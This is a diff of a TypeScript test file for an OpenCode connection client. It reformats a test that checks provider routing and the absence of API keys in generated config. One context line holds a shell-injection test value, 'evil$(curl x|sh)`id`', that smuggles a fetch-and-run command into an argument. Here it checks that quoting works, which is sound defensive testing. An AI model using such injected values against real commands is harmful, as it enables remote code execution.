@@ -343,30 +343,28 @@ describe("OpenCode connection client", () => {
     expect(commands[1]).toBe("opencode mcp auth 'evil$(curl x|sh)`id`'");
   });
 
-  it.each([
-    "anthropic",
-    "openai",
-    "gemini",
-    "groq",
-  ] as const)("routes only the selected credentialed provider when reviewing %s", (provider) => {
-    const config = jsonSnippet(proxySteps("opencode", { provider }));
-    const rootUrl = `http://localhost:9000/v1`;
-    const route = OPENCODE_PASSTHROUGH_PROVIDER_ROUTES.find(
-      (candidate) => candidate.provider === provider,
-    );
-    expect(route).toBeDefined();
-    if (!route) throw new Error(`Missing OpenCode route for ${provider}`);
-    expect(config.enabled_providers).toEqual([route.openCodeProviderId]);
-    expect(Object.keys(config.provider)).toEqual([route.openCodeProviderId]);
-    const entry = config.provider[route.openCodeProviderId];
-    expect(entry.options).toMatchObject({
-      baseURL: openCodePassthroughBaseUrl(rootUrl, route),
-      headers: { [EXTERNAL_AGENT_ID_HEADER]: OPENCODE_CLIENT_ID },
-    });
-    expect(entry).not.toHaveProperty("apiKey");
-    expect(entry).not.toHaveProperty("npm");
-    expect(entry).not.toHaveProperty("models");
-  });
+  it.each(["anthropic", "openai", "gemini", "groq"] as const)(
+    "routes only the selected credentialed provider when reviewing %s",
+    (provider) => {
+      const config = jsonSnippet(proxySteps("opencode", { provider }));
+      const rootUrl = `http://localhost:9000/v1`;
+      const route = OPENCODE_PASSTHROUGH_PROVIDER_ROUTES.find(
+        (candidate) => candidate.provider === provider,
+      );
+      expect(route).toBeDefined();
+      if (!route) throw new Error(`Missing OpenCode route for ${provider}`);
+      expect(config.enabled_providers).toEqual([route.openCodeProviderId]);
+      expect(Object.keys(config.provider)).toEqual([route.openCodeProviderId]);
+      const entry = config.provider[route.openCodeProviderId];
+      expect(entry.options).toMatchObject({
+        baseURL: openCodePassthroughBaseUrl(rootUrl, route),
+        headers: { [EXTERNAL_AGENT_ID_HEADER]: OPENCODE_CLIENT_ID },
+      });
+      expect(entry).not.toHaveProperty("apiKey");
+      expect(entry).not.toHaveProperty("npm");
+      expect(entry).not.toHaveProperty("models");
+    },
+  );
 
   it("keeps the supported provider list in sync with the routed catalog", () => {
     const client = CONNECT_CLIENTS.find(({ id }) => id === "opencode");
